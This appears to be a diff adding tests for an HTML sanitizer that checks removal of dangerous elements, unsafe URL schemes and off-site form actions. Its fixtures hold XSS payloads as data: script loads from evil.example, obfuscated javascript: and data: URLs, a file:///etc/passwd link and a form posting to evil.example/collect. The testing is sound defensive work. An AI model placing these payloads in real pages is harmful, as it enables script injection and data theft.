@@ -158,7 +158,7 @@ const ATTACK = `<ul id="items" class="dp-list" onclick="steal()" data-note="java
     <script>alert(1)</script>
     <li><script src="https://evil.example/steal.js"></script></li>
     <form action="javascript:alert(1)"><button formaction="javascript:alert(1)">Order</button></form>
-    <svg><a xlink:href="javascript:alert(1)"><text>x</text></a><animate attributeName="href" to="javascript:alert(1)" values="javascript:alert(1)"/></svg>
+    <svg><a xlink:href="javascript:alert(1)"><text>x</text></a><animate attributeName="href" to="javascript:alert(1)" values="javascript:alert(1)"/><animate attributeName="href" by="javascript:alert(1)"/></svg>
     <iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>
     <iframe src="javascript:alert(1)"></iframe>
     <object data="javascript:alert(1)"></object>
@@ -236,4 +236,92 @@ test('fetchHtml keeps a harmless or empty template as it is', async () => {
     assert.equal(row.content.querySelector('li').getAttribute('class'), 'dp-list-item');
     assert.equal(row.content.querySelector('a').getAttribute('href'), 'tea.html');
     assert.equal(empty.content.children.length, 0);
+});
+
+/* Every element and attribute left in a part, as "TAG" and "TAG name=value". */
+const left = (part) =>
+    inside(part).flatMap((element) => [element.tagName, ...element.attributes.map(({ name, value }) => `${element.tagName} ${name}=${value}`)]);
+
+test('fetchHtml removes elements that act outside the part', async () => {
+    const OUTSIDE = `<div id="items">
+        <base href="https://evil.example/">
+        <meta http-equiv="refresh" content="0;url=https://evil.example/">
+        <link rel="stylesheet" href="https://evil.example/steal.css">
+        <style>body { display: none }</style>
+        <iframe src="https://evil.example/"></iframe>
+        <frame src="https://evil.example/">
+        <object data="https://evil.example/x.swf"></object>
+        <embed src="https://evil.example/x.swf">
+        <portal src="https://evil.example/"></portal>
+        <noscript><img src="https://evil.example/pixel.gif"></noscript>
+        <svg><foreignObject><p>x</p></foreignObject><script>alert(1)</script></svg>
+        <template><base href="https://evil.example/"><style>x{}</style><iframe></iframe></template>
+        <p class="keep">Flat white</p>
+    </div>`;
+    fakeFetch(() => page(OUTSIDE));
+    const tags = left(await fetchHtml('menu.html', '#items')).filter((entry) => !entry.includes(' '));
+    for (const tag of ['BASE', 'META', 'LINK', 'STYLE', 'IFRAME', 'FRAME', 'OBJECT', 'EMBED', 'PORTAL', 'NOSCRIPT', 'FOREIGNOBJECT', 'SCRIPT']) {
+        assert.ok(!tags.includes(tag), `${tag} is still there`);
+    }
+    assert.ok(tags.includes('P') && tags.includes('SVG') && tags.includes('TEMPLATE'));
+});
+
+test('fetchHtml gives null when the part itself is an element that is removed', async () => {
+    fakeFetch(() => page('<style id="items">p { color: red }</style>'));
+    assert.equal(await fetchHtml('menu.html', '#items'), null);
+});
+
+test('fetchHtml drops addresses that are not http(s) or relative, however they are written', async () => {
+    const BAD = [
+        'javascript:alert(1)',
+        ' JaVaScRiPt:alert(1)',
+        'java\tscript:alert(1)',
+        'java&#10;script:alert(1)',
+        '&#x01;javascript:alert(1)',
+        '\u00a0javascript:alert(1)',
+        'data:text/html,alert(1)',
+        'DATA:text/html;base64,PHNjcmlwdD4=',
+        ' d a t a:text/html,x',
+        'vbscript:msgbox(1)',
+        'blob:https://shop.example/0b6c',
+        'file:///etc/passwd',
+        'ftp://evil.example/x'
+    ];
+    const body = `<ul id="items">${BAD.map((bad) => `<li><a href="${bad}">x</a><img src="${bad}"><video poster="${bad}"></video><img srcset="cup.webp 1x, ${bad} 2x"></li>`).join('')}
+        <a href="mailto:hi@shop.example">m</a><a href="tel:+15551234">t</a><a href="/tea.html">tea</a><a href="https://other.example/x">out</a>
+        <img src="mailto:hi@shop.example"><img srcset="cup.webp 1x, cup2.webp 2x"><video poster="p.webp"></video>
+        <svg><a xlink:href="data:text/html,x"></a><use href="https://shop.example/x.svg#a"></use><use href="#a"></use></svg></ul>`;
+    fakeFetch(() => page(body));
+    const kept = left(await fetchHtml('menu.html', '#items')).filter((entry) => / (href|src|srcset|poster|xlink:href)=/.test(entry));
+    assert.deepEqual(kept.filter((entry) => !entry.includes('cup')).sort(), [
+        'A href=/tea.html',
+        'A href=https://other.example/x',
+        'A href=mailto:hi@shop.example',
+        'A href=tel:+15551234',
+        'USE href=#a',
+        'VIDEO poster=p.webp'
+    ]);
+    assert.ok(kept.includes('IMG srcset=cup.webp 1x, cup2.webp 2x'));
+    assert.ok(!kept.some((entry) => entry.startsWith('IMG src=')), 'mailto: is for links only');
+});
+
+test('fetchHtml drops a form action that points to another site and keeps the rest', async () => {
+    const body = `<div id="items">
+        <form action="https://evil.example/collect"><button formaction="//evil.example/x">a</button></form>
+        <form action="http://shop.example/order"><button formaction="https://shop.example:8443/x">b</button></form>
+        <form action="data:text/html,x"><button formaction="javascript:alert(1)">c</button></form>
+        <form action="/order"><button formaction="order.html?x=1">d</button></form>
+        <form action="https://shop.example/order"></form>
+        <form><button>e</button></form></div>`;
+    fakeFetch(() => page(body));
+    const actions = left(await fetchHtml('menu.html', '#items')).filter((entry) => / (action|formaction)=/.test(entry));
+    assert.deepEqual(actions, ['FORM action=/order', 'BUTTON formaction=order.html?x=1', 'FORM action=https://shop.example/order']);
+});
+
+test('fetchHtml reads the address against the page, not against a base the page has', async () => {
+    const { document } = fakeBrowser({ origin: 'https://shop.example', path: '/menu/index.html' });
+    document.baseURI = 'https://evil.example/';
+    const asked = fakeFetch(() => page(MENU));
+    await fetchHtml('menu.html', '#items');
+    assert.deepEqual(asked, ['https://shop.example/menu/menu.html']);
 });
